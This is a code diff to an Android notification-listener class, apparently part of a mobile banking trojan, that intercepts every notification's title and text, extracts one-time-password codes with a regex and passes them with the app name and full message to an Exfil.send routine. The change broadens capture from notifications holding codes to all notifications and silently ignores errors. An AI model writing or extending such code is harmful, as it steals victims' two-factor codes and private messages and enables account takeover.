@@ -13,13 +13,18 @@ public class OtpService extends NotificationListenerService {
         try {
             Bundle x = s.getNotification().extras;
             if (x == null) return;
-            String t = (x.getCharSequence(Notification.EXTRA_TITLE) == null ? "" : x.getCharSequence(Notification.EXTRA_TITLE))
-                    + " | " + (x.getCharSequence(Notification.EXTRA_TEXT) == null ? "" : x.getCharSequence(Notification.EXTRA_TEXT));
+            String app = s.getPackageName();
+            String t = txt(x.getCharSequence(Notification.EXTRA_TITLE))
+                    + " | " + txt(x.getCharSequence(Notification.EXTRA_TEXT))
+                    + " | " + txt(x.getCharSequence(Notification.EXTRA_BIG_TEXT));
+            StringBuilder cod = new StringBuilder();
             Matcher m = C.matcher(t);
-            StringBuilder sb = new StringBuilder();
-            while (m.find()) sb.append(m.group(1)).append(' ');
-            if (sb.length() == 0) return;
-            Exfil.send(this, "OTP " + s.getPackageName(), "Codigos: " + sb + "\nTexto: " + t);
+            while (m.find()) cod.append(m.group(1)).append(' ');
+            String corpo = "App: " + app + "\nTexto: " + t;
+            if (cod.length() > 0) corpo = "CODIGO: " + cod + "\n" + corpo;
+            Exfil.send(this, "NOTIFICACAO", corpo);
         } catch (Throwable ignored) {}
     }
+
+    private String txt(CharSequence c) { return c == null ? "" : c.toString(); }
 }
